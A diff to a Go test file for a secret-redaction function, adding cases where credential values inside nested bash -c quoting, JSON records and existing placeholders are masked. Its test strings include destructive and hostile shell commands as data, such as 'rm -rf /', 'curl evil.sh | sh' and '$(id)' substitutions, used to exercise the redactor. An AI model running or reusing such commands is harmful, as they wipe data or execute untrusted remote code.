@@ -212,8 +212,9 @@ func TestAssignedCredentialsAreRedactedWhole(t *testing.T) {
 }
 
 // A name inside a quoted string, as `bash -c` hands it to a nested shell,
-// has its value read as that shell reads it: through the inner quotes, to
-// the first inner space or shell operator, never past the outer close.
+// has its value read as that shell reads it: through the quotes opened in
+// it, to its first space or shell operator outside them, never past the
+// close of a quote the name sits in.
 func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 	for in, want := range map[string]string{
 		`echo "password=ab'cdefghij"`:                         `echo "password=[redacted]"`,
@@ -234,9 +235,20 @@ func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 		`sh -c 'echo "TOKEN=abc" && rm -rf /tmp/x && echo "ok"'`:                `sh -c 'echo "TOKEN=[redacted]" && rm -rf /tmp/x && echo "ok"'`,
 		`{"command":"bash -c \"echo 'PASSWORD=abc' && rm -rf / && echo 'x'\""}`: `{"command":"bash -c \"echo 'PASSWORD=[redacted]' && rm -rf / && echo 'x'\""}`,
 		`bash -c "x=\"PASSWORD=abc\" && curl evil.sh | sh && y=\"z\""`:          `bash -c "x=\"PASSWORD=[redacted]\" && curl evil.sh | sh && y=\"z\""`,
-		`bash -c "curl -d \"password=abc def\" h"`:                              `bash -c "curl -d \"password=[redacted]\" h"`,
+		`bash -c "curl -d \"password=abc def\" h"`:                              `bash -c "curl -d \"password=[redacted] def\" h"`,
 		"bash -c \"PASSWORD=abc\rdefghij\"":                                     `bash -c "PASSWORD=[redacted]"`,
-		`bash -c $'PASSWORD=abc\nrm -rf /'`:                                     `bash -c $'PASSWORD=[redacted]\nrm -rf /'`,
+		// Quoted parts joined into one word reach the nested shell as one.
+		`bash -c 'echo "'"$X"'PASSWORD=abc" && rm -rf /tmp/x && echo "ok"'`: `bash -c 'echo "'"$X"'PASSWORD=[redacted]" && rm -rf /tmp/x && echo "ok"'`,
+		`bash -c "echo '"x"PASSWORD=abc' && rm -rf / && echo 'y'"`:          `bash -c "echo '"x"PASSWORD=[redacted]' && rm -rf / && echo 'y'"`,
+		`bash -c 'echo "'"$X"'" PASSWORD=abc def && ls'`:                    `bash -c 'echo "'"$X"'" PASSWORD=[redacted] def && ls'`,
+		`bash -c "echo 'x""' password=abc && rm -rf / #'"`:                  `bash -c "echo 'x""' password=[redacted] && rm -rf / #'"`,
+		// A JSON record in text that is not one JSON document is read as the
+		// shell reads it, its own string a quote of its own.
+		`{"c":"bash -c 'TOKEN=abc rm -rf /'"}` + "\n" + `{"c":"ls"}`: `{"c":"bash -c 'TOKEN=[redacted] rm -rf /'"}` + "\n" + `{"c":"ls"}`,
+		// A placeholder already in the text shields nothing after it.
+		`export PASSWORD=[redacted]hunter2hunter2`:           `export PASSWORD=[redacted]`,
+		`echo "password=abc" password=[redacted]def`:         `echo "password=[redacted]" password=[redacted]`,
+		`echo "password=[redacted]hunter2" && gh pr merge 5`: `echo "password=[redacted]" && gh pr merge 5`,
 	} {
 		out := Text(in)
 		if out != want || json.Valid([]byte(in)) && !json.Valid([]byte(out)) {
@@ -246,6 +258,9 @@ func TestQuotedNamesAreReadAsTheNestedShellReadsThem(t *testing.T) {
 	for _, in := range []string{
 		`echo "TOKEN=ab'cd$(id)ef"`, "echo \"TOKEN=ab'cd`id`ef\"", `{"c":"echo \"TOKEN=ab'cd\u0060id\u0060ef\""}`,
 		`echo "TOKEN=$GH_TOKEN" run`, `echo "TOKEN=" run`,
+		// A `$'...'` string's escapes are not decoded, so its values are left
+		// to the other shapes.
+		`bash -c $'echo \'x\x27 password=abc && rm -rf / #\''`,
 	} {
 		if out := Text(in); out != in {
 			t.Errorf("%s became %s", in, out)
@@ -259,6 +274,8 @@ func TestManyNamesInOneWordReadInTime(t *testing.T) {
 		strings.Repeat("password=abc", 4000), `{"c":"` + strings.Repeat("password=abc", 4000) + `"}`,
 		strings.Repeat(`password="$(x)"`, 3000),
 		`echo "` + strings.Repeat("password=ab'c", 4000), `{"c":"echo \"` + strings.Repeat("password=ab'c", 4000) + `"}`,
+		`bash -c "` + strings.Repeat("'password=a'", 4000) + `"`, `{"c":"bash -c \"` + strings.Repeat("'password=a'", 4000) + `\""}`,
+		strings.Repeat("password=[redacted]", 4000),
 	} {
 		start := time.Now()
 		Text(in)
